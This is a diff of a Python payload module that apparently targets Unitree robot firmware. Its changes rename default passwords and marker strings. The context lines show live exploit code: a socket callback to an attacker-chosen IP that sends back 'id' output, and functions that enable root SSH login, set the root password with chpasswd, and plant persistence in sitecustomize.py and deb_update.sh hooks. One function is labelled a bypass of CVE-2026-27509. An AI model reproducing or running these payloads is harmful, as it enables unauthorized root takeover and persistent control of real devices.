@@ -207,14 +207,14 @@ try:
     _s.settimeout(5)
     _s.connect(('{callback_ip}', {callback_port}))
     _out = subprocess.check_output(['id'], stderr=subprocess.STDOUT)
-    _s.send(b'UNLEASH_OK: ' + _out)
+    _s.send(b'LETS_MAKE_IT_OK: ' + _out)
     _s.close()
 except Exception:
     pass
 """
 
 
-def payload_ssh(password="unleash", callback_ip=None, callback_port=19999,
+def payload_ssh(password="lets-make-it", callback_ip=None, callback_port=19999,
                 hotkey="L1+Y"):
     """Enable SSH, set root password, permit root login."""
     cmds = [
@@ -268,7 +268,7 @@ def payload_custom(command, callback_ip=None, callback_port=19999,
     )
 
 
-def payload_ssh_persist(password="unleash", callback_ip=None,
+def payload_ssh_persist(password="lets-make-it", callback_ip=None,
                         callback_port=19999, hotkey="L1+Y"):
     """Install ssh_guard.sh for persistent SSH across reboots."""
     code = "import os\n"
@@ -412,7 +412,7 @@ def payload_bypass_escalate(unfiltered_code, hotkey="L1+Y"):
     )
 
 
-def payload_sitecustomize_ssh(password="unleash", hotkey="L1+Y"):
+def payload_sitecustomize_ssh(password="lets-make-it", hotkey="L1+Y"):
     """Enable SSH via sitecustomize.py injection (firmware >= 1.1.14/15).
 
     Technique discovered by thiago. Persistence via deb_update.sh hook
@@ -450,7 +450,7 @@ def payload_sitecustomize_ssh(password="unleash", hotkey="L1+Y"):
         "mkdir -p /run/sshd && chmod 755 /run/sshd && chown root:root /run/sshd"
     )
     persist_lines = (
-        f"### UnLeash-Lite: SSH persist\\n"
+        f"### lets-make-it: SSH persist\\n"
         f"sed -i 's/^#*[[:space:]]*PermitRootLogin.*/PermitRootLogin yes/' /etc/ssh/sshd_config\\n"
         f"echo 'root:{password}' | /usr/sbin/chpasswd\\n"
         f"systemctl enable ssh\\n"
@@ -460,7 +460,7 @@ def payload_sitecustomize_ssh(password="unleash", hotkey="L1+Y"):
         'import os\n'
         f'os.system("{sshd_setup} && {chpasswd} && {sshd_cmd}")\n'
         f'_f = "/unitree/var/data/deb_update/deb_update.sh"\n'
-        f'_m = "### UnLeash-Lite: SSH persist"\n'
+        f'_m = "### lets-make-it: SSH persist"\n'
         'try:\n'
         '    _r = open(_f).read()\n'
         'except Exception:\n'
@@ -498,7 +498,7 @@ def payload_sitecustomize_ssh(password="unleash", hotkey="L1+Y"):
     )
 
 
-def payload_init_ssh_persist(password="unleash", hotkey="L1+Y"):
+def payload_init_ssh_persist(password="lets-make-it", hotkey="L1+Y"):
     """Install ssh_guard.sh persistence after init-ssh (firmware >= 1.1.14/15).
 
     Drop-in replacement for the deb_update.sh hook that ships with init-ssh,
@@ -572,7 +572,7 @@ def payload_init_ssh_persist(password="unleash", hotkey="L1+Y"):
     )
 
 
-def payload_bypass_ssh(password="unleash", hotkey="L1+Y"):
+def payload_bypass_ssh(password="lets-make-it", hotkey="L1+Y"):
     """Enable SSH via cron job (CVE-2026-27509 bypass).
 
     Two-file write: patches /etc/pam.d/cron to tolerate clock skew (Go2
